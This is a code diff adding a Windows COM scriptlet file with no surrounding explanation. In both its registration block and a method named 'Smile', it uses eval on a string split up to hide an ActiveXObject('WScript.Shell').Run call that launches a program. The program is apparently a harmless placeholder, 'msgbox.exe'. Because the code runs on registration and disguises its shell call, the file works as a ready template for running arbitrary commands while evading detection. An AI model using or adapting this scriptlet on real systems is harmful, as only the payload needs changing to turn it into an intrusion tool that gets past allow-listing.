@@ -1,0 +1,22 @@
+<?XML version="1.0"?>
+<scriptlet>
+<registration description="L" progid="L" version="1.00" classid="{00000000-0000-0000-0000-000000000000}">
+	<script language="JScript">
+		<![CDATA[
+			eval("var acti = new ActiveX" + "Object(\"" + "WScript.Shell\").Run(\"msgbox.exe\");");
+		]]>
+	</script>
+</registration>
+
+<public>
+    <method name="Smile"></method>
+</public>
+<script language="JScript">
+<![CDATA[
+	function Smile()
+	{
+		eval("var acti = new ActiveX" + "Object(\"" + "WScript.Shell\").Run(\"msgbox.exe\");");
+	}
+]]>
+</script>
+</scriptlet>
